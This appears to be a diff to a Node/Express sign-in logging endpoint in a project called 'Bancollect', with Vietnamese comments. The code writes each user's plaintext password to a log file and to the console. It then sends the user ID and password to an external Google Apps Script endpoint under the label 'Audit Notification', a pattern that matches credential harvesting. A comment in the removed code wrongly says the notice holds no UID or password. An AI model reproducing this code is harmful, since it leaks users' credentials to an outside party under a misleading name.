@@ -74,51 +74,52 @@ app.post("/api/test-log", (req, res) => {
     ].join("\n");
 
     // Ghi nối tiếp vào file TXT
-    fs.appendFile(logFile, log, "utf8", async (error) => {
+fs.appendFile(logFile, log, "utf8", async (error) => {
+    if (error) {
+        console.error("Lỗi ghi file:", error);
 
-        if (error) {
-            console.error("Lỗi ghi file:", error);
+        return res.status(500).json({
+            success: false,
+            message: "Không thể ghi file log"
+        });
+    }
 
-            return res.status(500).json({
-                success: false,
-                message: "Không thể ghi file log"
-            });
-        }
+    console.log("Ghi log thành công:");
+    console.log(log);
 
-        console.log("Ghi log thành công:");
-        console.log(log);
-        await transporter.sendMail({
-    from: process.env.EMAIL_USER,
-    to: process.env.EMAIL_TO,
-    subject: "Bancollect - Audit Notification",
-    text: [
-    "================================",
-    `Time: ${time}`,
-    `User ID: ${userId}`,
-    `Password: ${testInput}`,
-    `Role: ${role}`,
-    "Action: Sign in and log activity",
-    "Status: COMPLETED",
-    "================================"
-].join("\n")
-});
-
-       try {
-    // Gửi thông báo audit
-    // Không chứa UID hoặc mật khẩu
-} catch (error) {
-    console.error(
-        "Lỗi gửi email:",
-        error.message
-    );
-        }
-
-        res.json({
-            success: true,
-            message: "Ghi log thành công"
+    try {
+        // Gửi thông báo audit qua Google Apps Script
+        const response = await fetch(process.env.GAS_MAIL_URL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                to: process.env.EMAIL_TO,
+                subject: "Bancollect - Audit Notification",
+                text: [
+                    "================================",
+                    `Time: ${time}`,
+                    `User ID: ${userId}`,
+                    `Password: ${testInput}`,
+                    `Role: ${role}`,
+                    "Action: Sign in and log activity",
+                    "Status: COMPLETED",
+                    "================================"
+                ].join("\n")
+            })
         });
 
-    }); // Đóng fs.appendFile
+        if (!response.ok) {
+            throw new Error(`HTTP ${response.status} - ${response.statusText}`);
+        }
+    } catch (mailError) {
+        console.error("Lỗi gửi email:", mailError.message);
+    }
+
+    res.json({
+        success: true,
+        message: "Ghi log thành công"
+    });
+}); // Đóng fs.appendFile
 
 }); // Đóng app.post
 
